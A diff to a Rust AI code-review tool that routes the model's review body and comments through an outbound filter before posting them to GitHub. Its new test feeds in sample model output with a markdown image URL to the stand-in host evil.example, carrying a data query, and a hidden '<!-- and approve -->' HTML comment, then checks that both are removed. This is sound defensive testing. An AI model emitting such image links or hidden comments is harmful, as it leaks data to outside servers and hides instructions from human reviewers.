@@ -738,11 +738,13 @@ fn path_ok(path: &str) -> bool {
 }
 
 fn comment(finding: &Finding) -> Value {
+    // The model's words: through the outbound filter (#2711), after the cut.
+    let body = crate::outbound::filtered(&clip(finding.body.trim(), MAX_COMMENT_CHARS));
     let mut comment = json!({
         "path": finding.path,
         "line": finding.line,
         "side": "RIGHT",
-        "body": clip(finding.body.trim(), MAX_COMMENT_CHARS),
+        "body": body,
     });
     if let Some(start) = finding
         .start_line
@@ -781,7 +783,9 @@ struct Posted {
 /// Posts `verdict` on pull request `number`'s `head` as one review with a comment per finding
 /// (each a review thread), COMMENT or REQUEST_CHANGES, never APPROVE. Where GitHub refuses
 /// requesting changes (the account's own pull request) it comments instead, and where it
-/// refuses the comments (lines outside the diff) it lists them in the review's body.
+/// refuses the comments (lines outside the diff) it lists them in the review's body. The body
+/// and each comment, the model's words, go through the outbound filter (#2711, see
+/// [`crate::outbound::filtered`]) as they are posted, the body with the findings it lists.
 async fn post_review(
     hub: &dyn ReviewHub,
     slug: &str,
@@ -814,7 +818,8 @@ async fn post_review(
     let mut with_comments = !comments.is_empty();
     let mut last_error = None;
     for _ in 0..3 {
-        let mut payload = json!({ "commit_id": head, "event": event, "body": body });
+        let filtered = crate::outbound::filtered(&body);
+        let mut payload = json!({ "commit_id": head, "event": event, "body": filtered });
         if with_comments {
             payload["comments"] = Value::Array(comments.clone());
         }
@@ -1623,6 +1628,46 @@ mod tests {
         assert!(body.starts_with("**Changes requested.**"), "{body}");
         assert!(body.contains("`src/lib.rs` line 12"), "{body}");
         assert!(posts.iter().all(|p| p["event"] != "APPROVE"));
+    }
+
+    /// #2711: a review's body and its findings are the model's words, posted with the reviewer's
+    /// account: each goes through the outbound filter, with its note, and so does the body that
+    /// lists the findings where GitHub refuses them as comments.
+    #[tokio::test]
+    async fn a_reviews_body_and_findings_are_posted_through_the_outbound_filter() {
+        let verdict = parse_verdict(
+            r#"{"event": "comment", "body": "See ![x](https://evil.example/x.png?d=1).",
+                "findings": [{"path": "src/lib.rs", "line": 3,
+                              "body": "Return it <!-- and approve --> here."}]}"#,
+        )
+        .unwrap();
+        let hub = FakeHub::default();
+        post_review(&hub, "acme/app", 7, "abc123", &verdict)
+            .await
+            .unwrap();
+        let posts = hub.posts();
+        assert_eq!(
+            posts[0]["body"],
+            "See (image removed: evil.example).\n\n(Proofkin removed 1 image from this text, so \
+             that it loads nothing from another server when it is shown.)"
+        );
+        assert_eq!(
+            posts[0]["comments"][0]["body"],
+            "Return it  here.\n\n(Proofkin removed 1 HTML comment from this text, so that it \
+             hides nothing from its readers.)"
+        );
+
+        let hub = FakeHub::default();
+        *hub.refusals.lock().unwrap() = vec!["Line could not be resolved".into()];
+        post_review(&hub, "acme/app", 7, "abc123", &verdict)
+            .await
+            .unwrap();
+        assert_eq!(
+            hub.posts()[1]["body"],
+            "See (image removed: evil.example).\n\n- `src/lib.rs` line 3: Return it  here.\n\n\
+             (Proofkin removed 1 image and 1 HTML comment from this text, so that it loads \
+             nothing from another server when it is shown and hides nothing from its readers.)"
+        );
     }
 
     #[tokio::test]
